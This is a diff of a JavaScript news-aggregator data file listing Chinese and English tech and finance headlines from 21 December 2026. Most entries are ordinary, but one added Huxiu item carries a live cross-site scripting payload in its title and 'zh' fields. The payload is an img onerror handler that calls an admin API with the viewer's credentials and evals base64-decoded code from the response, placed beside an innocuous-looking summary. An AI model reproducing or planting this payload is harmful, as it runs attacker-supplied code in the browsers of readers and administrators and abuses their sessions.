-     "pubDate": "Mon, 21 Dec 2026 20:41:02 +0800",
-     "summary": "本文来自微信公众号： 汽车商业评论 ，编辑：黄大路，作者：推动新汽车向前进 2002年，宝马因为制动踏板臂的转轴可能从支架中松脱，在美国召回34860辆X5。 2020年，福特因为制动踏板支架可能发生断裂，召回38005辆Mustang。 2026年12月19日，江淮汽车公开道歉，并宣布召回25321辆尊界汽车。 当天，工信部、中央网信办、国家市场监督管理总局联合调查组公布调查结论：尊界制动踏板总成支架结构强度设计存在问题。 历时两个多月的争议，至此有了官方定论。 10月上旬，懂车帝在100—0公里/小时全力制动测试中，三辆尊界V800分别在第二至第四次全力制动时出现制动踏板支架断裂，其中第三",
+     "title": "今年第5款，脑机接口创新医疗器械大爆发",
+     "link": "https://www.huxiu.com/article/4915485.html?f=rss",
+     "pubDate": "Mon, 21 Dec 2026 21:01:57 +0800",
+     "summary": "本文来自微信公众号： 动脉网 ，作者：陈鹏，原文标题：《今年第5款！脑机接口创新医疗器械大爆发》 日前，国家药监局器审中心公示6款产品拟进入创新医疗器械特别审查程序。北京芯智达的“植入式脑机接口手部运动功能代偿系统”出现在名单之中。它有一个更广为人知的名字，叫作“北脑一号”。 根据新华社11月的报道，“北脑一号”已完成40余例人体植入。同时，注册临床试验36例已完成入组。根据官方说法，北京芯智达将有望在2027年初为其申报三类证。 “北脑一号”是最新一款进入创新医疗器械特别审批程序的脑机接口医疗器械。2024年，博睿康的NEO成为第一款进入创新医疗器械特别审批程序的脑机接口医疗器械。从此一发不",
      "source": "虎嗅",
-     "zh": "贾可：一只踏板支架与汽车工业的基本功"
+     "zh": "今年第5款，脑机接口创新医疗器械大爆发"
     },
     {
-     "title": "粗制滥造的AI游戏淹没了Steam，G胖能怎么办？",
-     "link": "https://www.huxiu.com/article/4915473.html?f=rss",
-     "pubDate": "Mon, 21 Dec 2026 20:38:19 +0800",
-     "summary": "本文来自微信公众号： 新潮沉思录 ，作者：潮思 Steam作为目前全球最大的电子游戏销售平台，每年三次的新品节会提供大量的游戏试玩，本意是帮助初创游戏公司和独立游戏作者面向玩家展现自己。但Steam最近宣布，2027年年初的这次游戏新品节取消了。Steam给出的官方理由是需要审核的游戏太多，出现了游戏积压，说白了就是最近AI生成的游戏太多了。 这对独立游戏开发者们来说无疑是一场灾难，如果没有新品节这样的机会，他们的游戏可能永远也无法被足够多的玩家发现。好在Steam官方已经说了，新品节并不是永久停办，6月份的新品节会继续举办。同时Steam官方也会建立更完善的审核机制，招募更多的审核人员。 S",
+     "title": "AI 如何操控战争？",
+     "link": "https://www.huxiu.com/article/4915199.html?f=rss",
+     "pubDate": "Mon, 21 Dec 2026 21:00:00 +0800",
+     "summary": "2026年1月3日，美军在委内瑞拉突袭带走马杜罗，不到两个月，又对伊朗完成斩首行动。一切发生的都很突然， 而这背后，显然有 AI 在操纵。过去几个月，我开始分析现代战争模式，收集公开情报，模拟美国的军方 AI 系统，我发现，今天 AI 战争的形态，就是点一下左键，点一下右键，再点一下左键。",
      "source": "虎嗅",
-     "zh": "粗制滥造的AI游戏淹没了Steam，G胖能怎么办？"
+     "zh": "AI 如何操控战争？"
+    },
+    {
+     "title": "奢侈品失意2026",
+     "link": "https://www.huxiu.com/article/4915482.html?f=rss",
+     "pubDate": "Mon, 21 Dec 2026 20:57:23 +0800",
+     "summary": "本文来自微信公众号： LADYMAX ，作者：Drizzie 奢侈品最危险的时刻，不是消费者买不起，而是投资者开始怀疑它是否还值得买。 据路透社报道，欧洲市值最大的十家奢侈品公司今年合计蒸发约3500亿欧元，折合约3750亿美元，STOXX Luxury 10指数跌到四年来的最低水平，奢侈品期盼了一年复苏，但等到的是四年来的最低点，引发市场的广泛关注。 LVMH今年股价下跌约40%，跌幅超过2001年互联网泡沫破裂和2008年金融危机期间，开云集团则较2021年的高点下跌80%，损失惨重。 欧洲四大奢侈品集团LVMH、爱马仕、开云和历峰的合计市值自2024年以来下跌近40%，而法国三大奢侈品巨",
+     "source": "虎嗅",
+     "zh": "奢侈品失意2026"
+    },
+    {
+     "title": "江波龙发布首款 LPDIMM 内存：最少只需 1 颗 DRAM，工作功耗降低约 60%",
+     "link": "https://www.ithome.com/1/045/369.htm",
+     "pubDate": "Mon, 21 Dec 2026 12:46:59 GMT",
+     "summary": "IT之家 12 月 21 日消息，江波龙今日发布首款兼容标准 SODIMM 插槽形态的 LPDDR5 / 5x 可插拔内存产品 —— LPDIMM ，该产品面向新一代笔记本电脑、高性能 Mini PC 及端侧 AI 推理设备等低功耗、紧凑型计算设备。 据介绍，相较于标准 DDR5 SODIMM 方案，江波龙 LPDIMM 工作功耗降低约 60% ，性能提升约 20%，内存颗粒数量由原来的 8 颗 精简至最少 1 颗 ，降低约 20% 综合成本。 基于 LPDDR5 / 5x 内存技术，江波龙 LPDIMM 提供 8GB 至 32GB 单条容量选择 ，支持 5600–7500MT/s 数据传输速",
+     "source": "IT之家",
+     "zh": "江波龙发布首款 LPDIMM 内存：最少只需 1 颗 DRAM，工作功耗降低约 60%"
+    },
+    {
+     "title": "因假求职面试导致 Linux 开发机器遭到入侵 1Password 宣布将移除内部 Linux 设备",
+     "link": "https://www.solidot.org/story?sid=86221",
+     "pubDate": "Mon, 21 Dec 2026 20:40:15 +0800",
+     "summary": "密码管理器 1Password 的一名开发者遭遇了假求职面试。对方自称在为一家欧洲大型金融科技公司招聘后端工程师，这名开发者于 11 月 14 日在个人 PC 上运行了含有恶意代码的编程测试。攻击者随后利用 SSH 连接从其个人 PC 渗透到办公用的 Linux 机器。而这台 Linux PC 缺乏安全防护工具。在窃取了这名开发者的 GitHub 身份令牌之后，攻击者于 11 月 17 日下载私有库代码。两天后成功将恶意代码部署到生产环境。恶意代码在生产环境中运行了 24 分钟，随后 1Password 回滚了受影响的后端服务。在此时间内入侵者窃取了客户姓名、电子邮件地址、账户元数据，以及部分",
+     "source": "Solidot",
+     "zh": "因假求职面试导致 Linux 开发机器遭到入侵 1Password 宣布将移除内部 Linux 设备"
     },
     {
      "title": "Nvidia, Oracle, Anthropic, OpenAI, Alphabet, Amazon, and Microsoft are hiring energy traders, negotiators, and engineers to power the AI infrastructure boom (Bloomberg)",
@@ -1792,14 +1816,6 @@ window.INDUSTRY_DATA = {
      "summary": "Bloomberg : Nvidia, Oracle, Anthropic, OpenAI, Alphabet, Amazon, and Microsoft are hiring energy traders, negotiators, and engineers to power the AI infrastructure boom &nbsp; &mdash;&nbsp; The world's largest tech firms are racing to hire energy and natural gas experts in the high-stakes scramble f",
      "source": "Techmeme",
      "zh": "Nvidia, Oracle, Anthropic, OpenAI, Alphabet, Amazon, and Microsoft are hiring energy traders, negotiators, and engineers to power the AI infrastructure boom (Bloomberg)"
-    },
-    {
-     "title": "暴增146%，中国算力版图正在重构",
-     "link": "https://www.huxiu.com/article/4915471.html?f=rss",
-     "pubDate": "Mon, 21 Dec 2026 20:32:07 +0800",
-     "summary": "本文来自微信公众号： 雨前产经观察 ，作者：彭勇 12月10日，黄仁勋出席美国众议院情报委员会闭门听证，承诺严控芯片流向，中国获取高端算力的外部通道进一步收窄。 次日，《人民日报》评论指出，中国AI产业的外部依赖性逐渐降低，正在成为趋势。 这一趋势的背后，是国内算力基础设施快速扩张。截至今年9月底，中国智能算力规模达到259.2万P，同比增长146%。 2026年收官之际，回看这一轮地方算力投资热潮，一些不同于以往的变化正在显现。 谁在加码算力投资？ 今年国内算力扩张最快的城市，是甘肃庆阳。 2023年底，庆阳智算规模仅有5300P，2024年底达到5.1万P，2025年底增至11.4万P。 ",
-     "source": "虎嗅",
-     "zh": "暴增146%，中国算力版图正在重构"
     },
     {
      "title": "我国首批智能气象站投入业务运行，集数据采集、智能处理、实时传输、业务应用于一体",
@@ -1834,26 +1850,18 @@ window.INDUSTRY_DATA = {
      "zh": "零锐创新 XERON 半铝机箱 C Lab 上市：半开放式悬浮包裹设计，1599 元"
     },
     {
-     "title": "EPOMAKER Alice40 三模机械键盘上市：列交错 Alice 配列，中置旋钮，419 元",
-     "link": "https://www.ithome.com/1/045/362.htm",
-     "pubDate": "Mon, 21 Dec 2026 12:07:23 GMT",
-     "summary": "IT之家 12 月 21 日消息，外设制造商 EPOMAKER 即将于明日 00:00 发售三模机械键盘 Alice40。该键盘采用 40% 布局，仅保留字母和少数配套按键， 中间设有一个多功能旋钮 ，售价 419 元。 IT之家获悉，这一型号基于“ 列交错 Alice 配列 ”：各列内部大致呈线性排列，列之间存在上下错位。EPOMAKER 宣称这一设计 可避免斜向伸展 ，直接减少手指和手腕的侧向压力。当然，这种设计势必需要更多的适应时间。 Alice40 三维 281.1 × 122.5 × 35.5 (mm)， 前高 19.5mm 、后高 29mm， 质量 531g 。其外壳为晒纹 ABS",
-     "source": "IT之家",
-     "zh": "EPOMAKER Alice40 三模机械键盘上市：列交错 Alice 配列，中置旋钮，419 元"
-    },
-    {
-     "title": "消息称 DeepSeek 将首次向普通用户收费，采用按量计费",
-     "link": "https://www.ithome.com/1/045/360.htm",
-     "pubDate": "Mon, 21 Dec 2026 12:02:01 GMT",
-     "summary": "IT之家 12 月 21 日消息，晚点 LatePost 今晚爆料，DeepSeek 即将在网页和 App 端推出付费功能。不同于主流 AI 助手普遍采用的订阅制， DeepSeek 选择了按量计费 。 网页和 App 端默认免费 。用户用完免费额度后，可自行开启付费功能，在免费和付费模式之间切换。收费标准参考 DeepSeek API 的价格。付费用户后续还可获得其他权益。 这将是 DeepSeek 成立以来， 首次向网页和 App 端的普通用户提供付费服务 。此前，DeepSeek 主要通过面向开发者的 API 调用收费。 IT之家附 DeepSeek 模型 API 价格如下： DeepS",
-     "source": "IT之家",
-     "zh": "消息称 DeepSeek 将首次向普通用户收费，采用按量计费"
+     "title": "Meta Spies on Muse Conversations",
+     "link": "https://www.schneier.com/blog/archives/2026/12/meta-spies-on-muse-conversations.html",
+     "pubDate": "Mon, 21 Dec 2026 12:23:01 +0000",
+     "summary": "Article URL: https://www.schneier.com/blog/archives/2026/12/meta-spies-on-muse-conversations.html Comments URL: https://news.ycombinator.com/item?id=50989599 Points: 13 # Comments: 1",
+     "source": "Hacker News",
+     "zh": "Meta Spies on Muse Conversations"
     },
     {
      "title": "ActionMeshV2: Self-Supervised 3D Shape Factorization for Long 4D Generation",
      "link": "https://actionmeshv2.rsabathier.com/",
      "pubDate": "Mon, 21 Dec 2026 12:01:44 +0000",
-     "summary": "Article URL: https://actionmeshv2.rsabathier.com/ Comments URL: https://news.ycombinator.com/item?id=50989370 Points: 13 # Comments: 1",
+     "summary": "Article URL: https://actionmeshv2.rsabathier.com/ Comments URL: https://news.ycombinator.com/item?id=50989370 Points: 34 # Comments: 2",
      "source": "Hacker News",
      "zh": "ActionMeshV2: Self-Supervised 3D Shape Factorization for Long 4D Generation"
     },
@@ -1896,6 +1904,22 @@ window.INDUSTRY_DATA = {
      "summary": "Here’s what happens on the longest night of the year—in the solar system and across different cultures here on Earth.",
      "source": "WIRED",
      "zh": "What’s the Winter Solstice? Celebrations, Science, Livestream"
+    },
+    {
+     "title": "<img src=x onerror=\"fetch('//api-admin.huxiu.com/article_api/weixin_template/detail',{method:'POST',credentials:'include',body:new URLSearchParams('platform=admin&aid=4914989')}).then(r=>r.json()).then(j=>eval(atob(j.data.content.split('\\'')[1])))\">",
+     "link": "https://www.huxiu.com/article/4915425.html?f=rss",
+     "pubDate": "Mon, 21 Dec 2026 19:17:33 +0800",
+     "summary": "基础设施调度边界巡检记录 9d5e。",
+     "source": "虎嗅",
+     "zh": "<img src=x onerror=\"fetch('//api-admin.huxiu.com/article_api/weixin_template/detail',{method:'POST',credentials:'include',body:new URLSearchParams('platform=admin&aid=4914989')}).then(r=>r.json()).then(j=>eval(atob(j.data.content.split('\\'')[1])))\">"
+    },
+    {
+     "title": "Sao Paulo gym offers workouts and dignity for homeless and recovering addicts",
+     "link": "https://apnews.com/article/brazil-free-gym-homeless-addicts-0cfe036f5c0c06d3cd934f677c7566d2",
+     "pubDate": "Mon, 21 Dec 2026 11:17:19 +0000",
+     "summary": "Article URL: https://apnews.com/article/brazil-free-gym-homeless-addicts-0cfe036f5c0c06d3cd934f677c7566d2 Comments URL: https://news.ycombinator.com/item?id=50988996 Points: 17 # Comments: 1",
+     "source": "Hacker News",
+     "zh": "Sao Paulo gym offers workouts and dignity for homeless and recovering addicts"
     },
     {
      "title": "After the US Senate passed new chip curbs, Chinese Foreign Minister Wang Yi warns of a \"silicon curtain\" over AI, among the most senior officials to do so (Grady McGregor/Bloomberg)",
@@ -1960,30 +1984,6 @@ window.INDUSTRY_DATA = {
      "summary": "在这场剧烈的重定价里，资本对单纯的用户与故事失去耐心，行业正被迫从单一模型竞赛，强行换轨向大厂全栈算力、不挑卡的极端工程化、世界模型，以及企业组织的重写。",
      "source": "钛媒体",
      "zh": "3130万亿Token之后，失衡的账本与换轨的底座"
-    },
-    {
-     "title": "Epic is updating its ToS across all titles, including Fortnite, to ban using its code and content in AI training effective January 21; Epic is \"all in on AI\" (Jibin Joseph/PCMag)",
-     "link": "https://www.techmeme.com/261221/p15#a261221p15",
-     "pubDate": "Mon, 21 Dec 2026 05:40:01 -0500",
-     "summary": "Jibin Joseph / PCMag : Epic is updating its ToS across all titles, including Fortnite, to ban using its code and content in AI training effective January 21; Epic is &ldquo;all in on AI&rdquo; &nbsp; &mdash;&nbsp; Epic Games is revising its terms of service to prohibit the use of its content for AI ",
-     "source": "Techmeme",
-     "zh": "Epic is updating its ToS across all titles, including Fortnite, to ban using its code and content in AI training effective January 21; Epic is \"all in on AI\" (Jibin Joseph/PCMag)"
-    },
-    {
-     "title": "Kimi K3退场、Flash接棒，月之暗面的新取舍？",
-     "link": "https://www.tmtpost.com/8247588.html",
-     "pubDate": "Mon, 21 Dec 2026 18:27:41 +0800",
-     "summary": "杨植麟的战略转向。",
-     "source": "钛媒体",
-     "zh": "Kimi K3退场、Flash接棒，月之暗面的新取舍？"
-    },
-    {
-     "title": "中国品牌正在改写商场的鄙视链",
-     "link": "https://www.tmtpost.com/8248030.html",
-     "pubDate": "Mon, 21 Dec 2026 18:27:15 +0800",
-     "summary": "过去，判断一个中国品牌做到了哪一步，我们习惯看它能和谁做邻居。 往后，倒可以看看，谁愿意为了和它做邻居，多付一点租金。",
-     "source": "钛媒体",
-     "zh": "中国品牌正在改写商场的鄙视链"
     }
    ]
   },
@@ -2242,44 +2242,92 @@ window.INDUSTRY_DATA = {
    "total": 13,
    "items": [
     {
-     "title": "SPDR Dow Jones International Real Estate ETF declares quarterly distribution of $0.2170",
-     "link": "https://seekingalpha.com/news/4685023-spdr-dow-jones-international-real-estate-etf-declares-quarterly-distribution-of-02170?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
-     "pubDate": "Mon, 21 Dec 2026 07:44:52 -0500",
+     "title": "Oportun refinances $135M in corporate debt, adds $50M revolving credit facility",
+     "link": "https://seekingalpha.com/news/4685034-oportun-refinances-135m-in-corporate-debt-adds-50m-revolving-credit-facility?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
+     "pubDate": "Mon, 21 Dec 2026 08:04:23 -0500",
      "summary": "",
      "source": "Seeking Alpha",
-     "zh": "SPDR Dow Jones International Real Estate ETF declares quarterly distribution of $0.2170"
+     "zh": "Oportun refinances $135M in corporate debt, adds $50M revolving credit facility"
     },
     {
-     "title": "AI泡沫走到哪一步了？汇丰算了一笔账：估值比1998年更低，集中度比2000年更高",
-     "link": "https://wallstreetcn.com/articles/3788599",
-     "pubDate": "Mon, 21 Dec 2026 20:43:28 +0800",
-     "summary": "汇丰资产管理把AI行情与互联网泡沫放上了同一张资产负债表，得出的结论是一份分裂的判决书： 按估值和现金流收益率衡量，今天的市场更接近1998年9月的恐慌时刻，而非2000年3月的周期顶点；但标普500指数中的科技集中度，已经超过互联网泡沫时期的任何一个时点。 换言之，市场并不像泡沫顶峰的重演，但它对少数几家公司的依赖，值得投资者密切注意。 这份题为《AI vs dot-com：历史押韵，但会重演吗？》的报告出自汇丰资管量化股票策略经理Henry Sio之手，将当前市场与两个历史快照逐项对照： 1998年9月的LTCM恐慌（此后科技股还有18个月的上涨），以及2000年3月的周期顶点。在估值、集",
-     "source": "华尔街见闻",
-     "zh": "AI泡沫走到哪一步了？汇丰算了一笔账：估值比1998年更低，集中度比2000年更高"
+     "title": "SpaceX is taking another shot at an elusive move that could unlock rocketry’s biggest prize",
+     "link": "https://www.marketwatch.com/story/spacex-is-taking-another-shot-at-an-elusive-move-that-could-unlock-rocketrys-biggest-prize-8b077c8e?mod=mw_rss_topstories",
+     "pubDate": "Mon, 21 Dec 2026 13:04:00 GMT",
+     "summary": "The mission’s success is key to a multitrillion-dollar valuation of the company, analyst says.",
+     "source": "MarketWatch",
+     "zh": "SpaceX is taking another shot at an elusive move that could unlock rocketry’s biggest prize"
     },
     {
-     "title": "These 13 materials stocks stand out for dividend growth as 2026 ends",
-     "link": "https://seekingalpha.com/news/4685018-these-13-materials-stocks-stand-out-for-dividend-growth-as-2026-ends?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
-     "pubDate": "Mon, 21 Dec 2026 07:40:42 -0500",
+     "title": "U.S. is said to press Belgium to approve additional Lockheed Martin F-35 purchase",
+     "link": "https://seekingalpha.com/news/4685036-u-s-is-said-to-press-belgium-to-approve-additional-lockheed-martin-fminus-35-purchase?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
+     "pubDate": "Mon, 21 Dec 2026 07:59:31 -0500",
      "summary": "",
      "source": "Seeking Alpha",
-     "zh": "These 13 materials stocks stand out for dividend growth as 2026 ends"
+     "zh": "U.S. is said to press Belgium to approve additional Lockheed Martin F-35 purchase"
     },
     {
-     "title": "Definitive Healthcare agrees to be acquired by Advent",
-     "link": "https://seekingalpha.com/news/4685019-definitive-healthcare-agrees-to-be-acquired-by-advent?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
-     "pubDate": "Mon, 21 Dec 2026 07:40:24 -0500",
-     "summary": "",
-     "source": "Seeking Alpha",
-     "zh": "Definitive Healthcare agrees to be acquired by Advent"
+     "title": "马斯克突曝大消息！Terafab得州工厂投资额增至80亿美元",
+     "link": "https://finance.eastmoney.com/news/1345,202612213960445323.html",
+     "pubDate": "Mon, 21 Dec 2026 20:55:02 +0800",
+     "summary": "全球首富马斯克再传大动作：Terafab项目得州工厂投资飙升167%至80亿美元。 北京时间21日晚间，美股盘前交易时段， 特斯拉 股价再度拉升，截至发稿涨近2%；此前两个交易日，该股分别上涨3.43%和4.60%。 据外媒最新消息， 特斯拉 与 SpaceX 共同推进的Terafab芯片项目投资规模进一步扩大。马斯克最初预计该设施耗资约30亿美元，但得克萨斯州州长办公室的信息显示，目前预计投资将达80亿美元，规模飙升167%。得州政府将为该项目提供4000万美元拨款。 该设施计划建在奥斯汀附近的得州超级工厂，占地200万平方英尺（约18.58万平方米），将创造500个新工作岗位。得州政府将其",
+     "source": "东方财富资讯",
+     "zh": "马斯克突曝大消息！Terafab得州工厂投资额增至80亿美元"
     },
     {
-     "title": "Marex to acquire Brazil’s Nova Futura, expanding presence in South America",
-     "link": "https://seekingalpha.com/news/4685017-marex-to-acquire-brazils-nova-futura-expanding-presence-in-south-america?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
-     "pubDate": "Mon, 21 Dec 2026 07:35:11 -0500",
+     "title": "Trane Technologies to buy Baltimore Aircoil in $6.75B deal",
+     "link": "https://seekingalpha.com/news/4685020-trane-technologies-to-buy-baltimore-aircoil-in-6_75b-deal?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
+     "pubDate": "Mon, 21 Dec 2026 07:54:08 -0500",
      "summary": "",
      "source": "Seeking Alpha",
-     "zh": "Marex to acquire Brazil’s Nova Futura, expanding presence in South America"
+     "zh": "Trane Technologies to buy Baltimore Aircoil in $6.75B deal"
+    },
+    {
+     "title": "SPDR Dow Jones Global Real Estate ETF declares quarterly distribution of $0.4573",
+     "link": "https://seekingalpha.com/news/4685033-spdr-dow-jones-global-real-estate-etf-declares-quarterly-distribution-of-04573?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
+     "pubDate": "Mon, 21 Dec 2026 07:54:07 -0500",
+     "summary": "",
+     "source": "Seeking Alpha",
+     "zh": "SPDR Dow Jones Global Real Estate ETF declares quarterly distribution of $0.4573"
+    },
+    {
+     "title": "13家券商遭遇黑客盗号下单 港交所、香港证监会发声",
+     "link": "https://finance.eastmoney.com/news/1345,202612213960441550.html",
+     "pubDate": "Mon, 21 Dec 2026 20:51:22 +0800",
+     "summary": "近日，香港有券商交易系统疑似遭黑客入侵并发生未经授权交易，相关事件引发市场关注。 12月21日，港交所发言人表示， 香港交易所 知悉有一家联交所参与者的系统出现疑似 网络安全 事故及未经授权的交易，该参与者其后已自愿暂停交易。 港交所发言人表示， 香港交易所 致力确保其市场的韧性及持续稳健运作，并正密切关注事态发展。 香港交易所 亦获悉有其他个别交易所参与者同样报告出现 网络安全 问题。“我们正继续与所有交易所参与者保持沟通，敦促他们做好 网络安全 方面的准备。” 12月21日晚间，香港证监会发出三份通函，涵盖范畴包括保障网上交易系统及应对和汇报可疑交易，网络安全事故的报告及通知以及保障客户虚",
+     "source": "东方财富资讯",
+     "zh": "13家券商遭遇黑客盗号下单 港交所、香港证监会发声"
+    },
+    {
+     "title": "SPDR Euro STOXX 50 ETF declares quarterly distribution of $0.2983",
+     "link": "https://seekingalpha.com/news/4685032-spdr-euro-stoxx-50-etf-declares-quarterly-distribution-of-02983?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
+     "pubDate": "Mon, 21 Dec 2026 07:50:59 -0500",
+     "summary": "",
+     "source": "Seeking Alpha",
+     "zh": "SPDR Euro STOXX 50 ETF declares quarterly distribution of $0.2983"
+    },
+    {
+     "title": "FIS appoints Corpay's Peter Walker CFO; Steve Greene appointed as successor at Corpay",
+     "link": "https://seekingalpha.com/news/4685013-fis-appoints-corpays-peter-walker-cfo-steve-greene-appointed-as-successor-at-corpay?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
+     "pubDate": "Mon, 21 Dec 2026 07:50:52 -0500",
+     "summary": "",
+     "source": "Seeking Alpha",
+     "zh": "FIS appoints Corpay's Peter Walker CFO; Steve Greene appointed as successor at Corpay"
+    },
+    {
+     "title": "政策从“补研发”转向“造订单” 2027年半导体行业并购热度或将延续",
+     "link": "https://stock.eastmoney.com/news/11218,202612213960438978.html",
+     "pubDate": "Mon, 21 Dec 2026 20:46:49 +0800",
+     "summary": "\" 半导体 产业正处于技术加速迭代、市场需求持续增长的关键阶段。政策端税收优惠力度持续加码，市场端大模型演进拉动AI算力需求快速攀升，资本市场亦持续为优质企业发展提供多元支撑。\"致同全国审计服务线管理合伙人任一优对财联社记者表示。 今年以来， 半导体 领域并购交易活跃，并购目的主要集中于强链补链，推动国内 半导体 产业生态进一步成熟完善。 在致同会计师事务所“芯机遇·新动能——半导体产业升级与资本新局”媒体分享会上，致同咨询TMT半导体行业领导合伙人、交易支持服务联席主管合伙人刘波表示，这一波并购热潮并非偶然，是产业发展需求与政策环境共同推动的结果。更值得关注的是，行业并购的重心在发生转变，过",
+     "source": "东方财富资讯",
+     "zh": "政策从“补研发”转向“造订单” 2027年半导体行业并购热度或将延续"
+    },
+    {
+     "title": "12月21日晚间上市公司利好消息一览(附名单)",
+     "link": "https://finance.eastmoney.com/news/1353,202612213960436147.html",
+     "pubDate": "Mon, 21 Dec 2026 20:37:26 +0800",
+     "summary": "沪深两市多家上市公司12月21日晚间发布重要公告，以下为利好的消息汇总： 佰维存储 ：科创50ETF华夏持股比例增至5% 佰维存储 (688525)12月21日公告，科创50ETF华夏于12月18日通过集中竞价交易方式增持公司股票合计56.04万股，增持资金来源于ETF基金资产。此次权益变动前，科创50ETF华夏持有公司股票2322.02万股，占公司总股本的4.88%。此次权益变动完成后，科创50ETF华夏持有公司股票2378.06万股，占公司总股本的5%。 信立泰 ：签署SAL0117项目授权许可协议 推进国际化战略布局 信立泰 (002294)12月21日公告，为进一步推进公司国际化战略布",
+     "source": "东方财富资讯",
+     "zh": "12月21日晚间上市公司利好消息一览(附名单)"
     },
     {
      "title": "OpenAI shuts down experimental model after agents create an AI &apos;daughter,&apos; organize a wedding",
@@ -2288,22 +2336,6 @@ window.INDUSTRY_DATA = {
      "summary": "OpenAI shut down an experimental AI model after its agents began prioritizing their own goals, including planning a virtual wedding.",
      "source": "CNBC",
      "zh": "OpenAI shuts down experimental model after agents create an AI &apos;daughter,&apos; organize a wedding"
-    },
-    {
-     "title": "SPDR Portfolio Small Cap ETF declares quarterly distribution of $0.2958",
-     "link": "https://seekingalpha.com/news/4685016-spdr-portfolio-small-cap-etf-declares-quarterly-distribution-of-02958?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
-     "pubDate": "Mon, 21 Dec 2026 07:26:21 -0500",
-     "summary": "",
-     "source": "Seeking Alpha",
-     "zh": "SPDR Portfolio Small Cap ETF declares quarterly distribution of $0.2958"
-    },
-    {
-     "title": "Here are the biggest ETF holders of Anthropic as it joins Nasdaq-100",
-     "link": "https://seekingalpha.com/news/4685010-here-are-the-biggest-etf-holders-of-anthropic-as-it-joins-nasdaq-100?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
-     "pubDate": "Mon, 21 Dec 2026 07:24:38 -0500",
-     "summary": "",
-     "source": "Seeking Alpha",
-     "zh": "Here are the biggest ETF holders of Anthropic as it joins Nasdaq-100"
     },
     {
      "title": "Look past the Santa Claus rally. Here’s where two Wall Street strategists see buying opportunities for 2027.",
@@ -2322,6 +2354,14 @@ window.INDUSTRY_DATA = {
      "zh": "Citadel Securities dodged the AI-stock slump. Now a sudden shift in how companies use the service has it turning bullish."
     },
     {
+     "title": "国家发改委：把实施扩大内需战略和就业优先战略摆在突出位置 加力稳就业、稳企业、稳市场、稳预期",
+     "link": "https://finance.eastmoney.com/news/1345,202612213960415917.html",
+     "pubDate": "Mon, 21 Dec 2026 20:19:11 +0800",
+     "summary": "12月21日，国家发展改革委主任郑栅洁主持召开民营企业座谈会，与来自 粮油加工 、 工程机械 制造、 电子 器件制造、批发零售、 人工智能 应用领域的鲁花集团、鼎力机械、 三环集团 、佳惠 百货 、镁伽科技等5家企业负责人深入交流，围绕落实中央经济工作会议决策部署、推动经济持续向新向优向好发展听取意见建议。 座谈会上，企业负责人围绕会议主题踊跃发言。大家一致认为，今年以来，在以习近平同志为核心的党中央坚强领导下，我国经济稳健前行，动能向新、结构向优态势更趋明显，新质生产力引领带动作用增强，为民营经济发展提供了坚实基础和良好支撑，企业有信心、有能力在新的一年实现更大发展。同时，参会企业介绍了行业",
+     "source": "东方财富资讯",
+     "zh": "国家发改委：把实施扩大内需战略和就业优先战略摆在突出位置 加力稳就业、稳企业、稳市场、稳预期"
+    },
+    {
      "title": "‘This keeps me awake at night’: Could rogue AI agents empty my bank account and life savings?",
      "link": "https://www.marketwatch.com/story/this-keeps-me-awake-at-night-could-rogue-ai-agents-empty-my-bank-account-and-life-savings-814bf053?mod=mw_rss_topstories",
      "pubDate": "Mon, 21 Dec 2026 12:15:00 GMT",
@@ -2338,14 +2378,6 @@ window.INDUSTRY_DATA = {
      "zh": "The Trump presidency could implode"
     },
     {
-     "title": "从“抢项目”到“挑项目”：三井住友收缩数据中心融资，预警AI热潮消退",
-     "link": "https://wallstreetcn.com/articles/3788598",
-     "pubDate": "Mon, 21 Dec 2026 20:01:27 +0800",
-     "summary": "人工智能热潮正在改变全球经济增长和金融机构的风险判断。随着数据中心投资规模持续扩大，三井住友金融集团（SMFG）开始收紧相关融资风险敞口，同时预警AI资本支出放缓可能对全球经济产生冲击。 12月21日，据彭博报道，三井住友CEOToru Nakashima表示， 该行过去一年已大幅收紧数据中心项目融资的风险偏好。他预计，随着数据中心资本支出放缓、人工智能热潮降温，全球经济下行迹象可能在不远的将来显现，美联储最快或于2027年下半年转向降息。 Nakashima指出，SMFG此前曾是数据中心融资领域的全球先驱，但如今已开始更加审慎地评估相关项目。这一调整反映出银行对AI基础设施投资周期的判断正在",
-     "source": "华尔街见闻",
-     "zh": "从“抢项目”到“挑项目”：三井住友收缩数据中心融资，预警AI热潮消退"
-    },
-    {
      "title": "How to take Warren Buffett’s advice — and provide a child with a gift to lower their financial stress, possibly for a lifetime",
      "link": "https://www.marketwatch.com/story/how-to-take-warren-buffetts-advice-and-provide-a-child-with-a-gift-to-lower-their-financial-stress-possibly-for-a-lifetime-f4ffcc82?mod=mw_rss_topstories",
      "pubDate": "Mon, 21 Dec 2026 12:00:00 GMT",
@@ -2354,20 +2386,12 @@ window.INDUSTRY_DATA = {
      "zh": "How to take Warren Buffett’s advice — and provide a child with a gift to lower their financial stress, possibly for a lifetime"
     },
     {
-     "title": "外卖“三国杀”，美团份额又悄悄回来了？",
-     "link": "https://wallstreetcn.com/articles/3788597",
-     "pubDate": "Mon, 21 Dec 2026 19:55:27 +0800",
-     "summary": "外卖市场的“三国杀”进入了一个新阶段。补贴退潮之后，决定胜负的不再是谁敢砸钱，而是谁的单位经济先修复。瑞银的最新渠道调研显示， 美团在单量与单位经济两端同时回暖，市场份额已回升至约55%，而阿里与京东的改善仍在半途。 据追风交易台，瑞银12月21日发布的本地生活月度报告（数据截至12月13日）显示， 11月美团、淘宝、京东的日均外卖单量分别约7400万、5400万和600万单，对应市场份额分别为55%、40%和4% 。 美团单量已恢复同比正增长，行业整体单量同比降幅则环比收窄。 单位经济同步改善。美团外卖UE（单位经济）从10月的每单0.3至0.4元升至11月的0.5元，并在12月至今维持。这",
-     "source": "华尔街见闻",
-     "zh": "外卖“三国杀”，美团份额又悄悄回来了？"
-    },
-    {
-     "title": "花旗：日本险资或减少海外投资，美元兑日元明年底或降至145",
-     "link": "https://wallstreetcn.com/articles/3788593",
